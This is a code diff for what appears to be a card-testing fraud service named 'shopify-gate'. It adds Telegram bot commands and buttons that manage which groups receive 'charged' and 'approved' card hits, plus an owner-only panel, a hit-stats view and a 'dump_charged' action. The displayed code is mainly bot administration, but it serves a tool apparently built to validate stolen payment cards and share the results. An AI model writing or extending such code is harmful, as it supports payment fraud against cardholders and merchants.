+            _tg_send_raw(chat_id, f"{EMOJI['bell']} Already in list: <code>{target}</code>")
+
+    elif cmd == "/delgc":
+        target = args[0] if args else (str(chat_id) if chat_type in ("group", "supergroup") else "")
+        if not target:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do ya GC me /delgc bhejo.")
+            return
+        if _group_del(target):
+            _tg_send_raw(chat_id, f"{EMOJI['trash']} Removed: <code>{target}</code>")
+        else:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} Not found: <code>{target}</code>")
+
+    elif cmd in ("/on", "/off"):
+        target = args[0] if args else (str(chat_id) if chat_type in ("group", "supergroup") else "")
+        if not target:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do ya GC me bhejo.")
+            return
+        g = _group_get(target)
+        if not g:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} Not found: <code>{target}</code>")
+            return
+        want = cmd == "/on"
+        if bool(g.get("enabled")) != want:
+            _group_toggle(target)
+        _tg_send_raw(chat_id, f"{'🟢 ON' if want else '🔴 OFF'} → <code>{target}</code>")
+
+    elif cmd == "/pushpanel":
+        gs = _groups_all()
+        if not gs:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} Koi GC nahi juda.")
+            return
+        ok = 0
+        for g in gs:
+            if _send_panel(g["chat_id"]):
+                ok += 1
+        _tg_send_raw(chat_id, f"{EMOJI['ok']} Panel sent to {ok}/{len(gs)} GCs.")
 
     else:
         _tg_send_raw(chat_id, f"{EMOJI['no']} Unknown command: <code>{cmd}</code>\n{EMOJI['speech']} Try /help")
@@ -308,11 +838,31 @@ def _handle_bot_command(cmd, chat_id, from_id):
 def _handle_callback(cb):
     from_id = cb.get("from", {}).get("id", "")
     cb_id = cb.get("id", "")
-    chat_id = cb.get("message", {}).get("chat", {}).get("id", "")
+    m = cb.get("message", {}) or {}
+    chat_id = m.get("chat", {}).get("id", "")
+    message_id = m.get("message_id", 0)
     data = cb.get("data", "")
 
+    # group toggle buttons — owner only
+    if data.startswith("gpanel|") or data.startswith("gtog|"):
+        if str(from_id) != str(ADMIN_CHAT_ID):
+            _tg_answer_callback(cb_id, "⛔ Owner only", alert=True)
+            return
+        mode, _, gid = data.partition("|")
+        state = _group_toggle(gid)
+        if state is None:
+            _tg_answer_callback(cb_id, "❓ GC list me nahi", alert=True)
+            return
+        _tg_answer_callback(cb_id, "🟢 Push ON" if state else "🔴 Push OFF")
+        if mode == "gpanel":
+            _tg_edit_text(chat_id, message_id, _panel_text(gid),
+                          reply_markup={"inline_keyboard": [[_toggle_button(gid)]]})
+        else:
+            _tg_edit_markup(chat_id, message_id, _hit_toggle_markup(gid))
+        return
+
     if str(from_id) != str(ADMIN_CHAT_ID):
-        _tg_answer_callback(cb_id, "⛔ Unauthorized")
+        _tg_answer_callback(cb_id, "⛔ Unauthorized", alert=True)
         return
 
     if data == "dump_charged":
@@ -334,17 +884,41 @@ def _handle_callback(cb):
             n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
             n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
         _tg_answer_callback(cb_id, "🏆 Stats loaded")
-        msg = (
+        _tg_send_raw(chat_id, (
             f"{EMOJI['trophy']} <b>HIT Stats</b> {EMOJI['fire']}\n"
             f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Charged:</b> {n_c}\n"
             f"{EMOJI['arrow']} {EMOJI['star']} <b>Approved:</b> {n_a}\n"
             f"{EMOJI['arrow']} {EMOJI['gem']} <b>Total:</b> {n_c + n_a}"
-        )
-        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+        ), reply_markup=_admin_keyboard())
 
     elif data == "status":
         _tg_answer_callback(cb_id, "🔄 Refreshing…")
         _handle_bot_command("/status", chat_id, from_id)
+
+    elif data == "gcpanel":
+        _tg_answer_callback(cb_id, "🗂 Groups")
+        text, kb = _groups_panel()
+        _tg_send_raw(chat_id, text, reply_markup=kb)
+
+    elif data.startswith("gdel|"):
+        gid = data.split("|", 1)[1]
+        if _group_del(gid):
+            _tg_answer_callback(cb_id, "🗑 Removed")
+        else:
+            _tg_answer_callback(cb_id, "❓ Not found")
+        text, kb = _groups_panel()
+        _tg_edit_text(chat_id, message_id, text, reply_markup=kb)
+
+    elif data == "gcadd_help":
+        _tg_answer_callback(cb_id, "➕ /addgc")
+        _tg_send_raw(chat_id, (
+            f"{EMOJI['plus']} <b>GC add kaise kare</b>\n"
+            f"{EMOJI['arrow']} 1) Bot ko GC me add karo (admin banao)\n"
+            f"{EMOJI['arrow']} 2) Us GC me <code>/addgc</code> bhejo — wahi GC jud jayega\n"
+            f"{EMOJI['arrow']} 3) Ya DM me <code>/addgc -1001234567890</code>\n"
+            f"{EMOJI['arrow']} 4) Ya kisi forwarded GC message pe reply karke <code>/addgc</code>\n\n"
+            f"{EMOJI['speech']} Har GC ka apna ON/OFF button hota hai."
+        ))
 
     else:
         _tg_answer_callback(cb_id, "❓ Unknown")
@@ -394,11 +968,12 @@ def _bot_poll_loop():
                 msg = upd.get("message") or {}
                 text = (msg.get("text") or "").strip()
                 chat_id = msg.get("chat", {}).get("id", "")
+                chat_type = msg.get("chat", {}).get("type", "private")
                 from_id = msg.get("from", {}).get("id", "")
                 if text.startswith("/"):
                     cmd = text.split()[0].split("@")[0].lower()
                     try:
-                        _handle_bot_command(cmd, chat_id, from_id)
+                        _handle_bot_command(cmd, chat_id, from_id, chat_type, msg)
                     except Exception as e:
                         print(f"[bot] cmd err: {e}", flush=True)
         except urllib.error.HTTPError as e:
@@ -2370,13 +2945,16 @@ def shopii_graphql():
 @app.route("/shopii/health", methods=["GET"])
 def health():
     api_ok, api_info = _tg_getme()
+    gs = _groups_all()
     return jsonify({
         "status": "ok",
         "service": "shopify-gate",
         "bot_api": "ok" if api_ok else "fail",
         "bot_username": api_info,
         "uptime_sec": int(time.time() - START_TIME),
-        "group_id": TELEGRAM_CHAT_ID,
+        "groups_total": len(gs),
+        "groups_enabled": sum(1 for g in gs if g.get("enabled")),
+        "bin_online": BIN_ONLINE,
         "admin_id": ADMIN_CHAT_ID,
     })
 
@@ -2388,6 +2966,7 @@ def _handle_all(e):
                     "Response": "ERROR", "Status": "false"}), 200
 
 
+_groups_load()
 threading.Thread(target=_bot_poll_loop, daemon=True).start()
 
 
